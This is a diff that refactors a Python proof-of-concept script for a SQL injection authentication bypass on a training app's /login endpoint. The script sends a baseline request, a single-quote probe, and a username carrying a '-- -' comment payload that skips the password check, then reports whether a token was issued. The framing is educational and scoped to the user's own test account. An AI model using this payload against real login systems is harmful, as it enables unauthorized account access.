@@ -1,78 +1,83 @@
 #!/usr/bin/env python3
 """
-sqli_login.py — demonstrate SQL injection auth bypass on the vuln-bank /login endpoint.
+Demonstrate the SQL injection auth bypass on VulnBank's /login.
 
-Ethical design: this PoC bypasses the *password check* for an account you name
-(use your OWN test account). It does NOT use an `OR 1=1` style payload that would
-log you in as the first row in the table (typically admin) — because on a shared
-training host that means accessing someone else's account.
+The login query drops the username straight into SQL, so a comment sequence in
+the username lets us end the query early and skip the password check.
 
-It runs three steps:
-  1. baseline  — your username + a deliberately wrong password (expect failure)
-  2. probe     — a single quote in username (expect a SQL error = injectable)
-  3. bypass    — username + comment sequence to drop the AND password check
+This PoC stays ethical on purpose: it bypasses the password for an account *you
+name* (use your own test account). It does not use `OR 1=1`, which would log you
+in as the first row in the table — usually the admin, i.e. someone else's account.
+
+It runs three steps so the writeup can show cause and effect:
+  1. baseline — your username with a wrong password (should fail)
+  2. probe    — a single quote in the username (a SQL error means it's injectable)
+  3. bypass   — username + `'-- -` to comment out the password check (should succeed)
 
 Authorized use only: your own local instance or a sanctioned training target.
 
-Usage:
+Example:
     python3 sqli_login.py --base https://vulnbank.org --username sj_test_xxxx
 """
+
 import argparse
 import json
-import sys
 import urllib.request
 import urllib.error
 
-UA = "OffSec-Portfolio-Recon/1.0 (educational; vuln-bank training)"
 
-
-def login(base, username, password, timeout):
+def login(base_url, username, password, timeout):
+    """POST credentials to /login. Return (status, parsed_body)."""
+    url = base_url.rstrip("/") + "/login"
     data = json.dumps({"username": username, "password": password}).encode()
-    req = urllib.request.Request(
-        base.rstrip("/") + "/login", data=data, method="POST",
-        headers={"Content-Type": "application/json", "User-Agent": UA},
+    request = urllib.request.Request(
+        url, data=data,
+        headers={"Content-Type": "application/json", "User-Agent": "day02-sqli"},
     )
     try:
-        with urllib.request.urlopen(req, timeout=timeout) as r:
-            return r.status, json.loads(r.read() or b"{}")
-    except urllib.error.HTTPError as e:
+        with urllib.request.urlopen(request, timeout=timeout) as response:
+            return response.status, json.loads(response.read() or b"{}")
+    except urllib.error.HTTPError as error:
+        body = error.read() or b"{}"
         try:
-            return e.code, json.loads(e.read() or b"{}")
-        except Exception:
-            return e.code, {}
+            return error.code, json.loads(body)
+        except json.JSONDecodeError:
+            return error.code, {}
 
 
 def show(label, status, body):
-    tok = body.get("token")
-    msg = body.get("message") or body.get("error", "")
-    print(f"[{label}] HTTP {status} | {str(msg)[:90]}")
-    if tok:
-        print(f"         -> token issued (auth bypassed): {tok[:32]}...")
+    """Print one step's result, and the token if the server issued one."""
+    message = body.get("message") or body.get("error", "")
+    print(f"[{label}] HTTP {status} | {str(message)[:90]}")
+    token = body.get("token")
+    if token:
+        print(f"         -> token issued (auth bypassed): {token[:32]}...")
 
 
 def main():
-    ap = argparse.ArgumentParser(description=__doc__,
-                                 formatter_class=argparse.RawDescriptionHelpFormatter)
-    ap.add_argument("--base", required=True)
-    ap.add_argument("--username", required=True, help="YOUR OWN test account username")
-    ap.add_argument("--timeout", type=float, default=25.0)
-    args = ap.parse_args()
-    u = args.username
+    parser = argparse.ArgumentParser(description="SQLi auth-bypass PoC for VulnBank /login.")
+    parser.add_argument("--base", required=True)
+    parser.add_argument("--username", required=True, help="your own test account username")
+    parser.add_argument("--timeout", type=float, default=25.0)
+    args = parser.parse_args()
 
-    print("1) baseline — correct username, wrong password")
-    show("baseline", *login(args.base, u, "definitely_wrong_pw", args.timeout))
+    print("1) baseline - correct username, wrong password")
+    status, body = login(args.base, args.username, "definitely_wrong_pw", args.timeout)
+    show("baseline", status, body)
 
-    print("\n2) probe — single quote to detect injection")
-    show("probe", *login(args.base, u + "'", "x", args.timeout))
+    print("\n2) probe - single quote to detect injection")
+    status, body = login(args.base, args.username + "'", "x", args.timeout)
+    show("probe", status, body)
 
-    print("\n3) bypass — comment out the password check (own account only)")
-    status, body = login(args.base, u + "'-- -", "ignored", args.timeout)
+    print("\n3) bypass - comment out the password check (own account only)")
+    status, body = login(args.base, args.username + "'-- -", "ignored", args.timeout)
     show("bypass", status, body)
 
-    ok = bool(body.get("token"))
-    print("\nRESULT:", "VULNERABLE — password check bypassed" if ok else "not bypassed")
-    return 0 if ok else 1
+    if body.get("token"):
+        print("\nRESULT: VULNERABLE - password check bypassed")
+    else:
+        print("\nRESULT: not bypassed")
 
 
 if __name__ == "__main__":
-    sys.exit(main())
+    main()
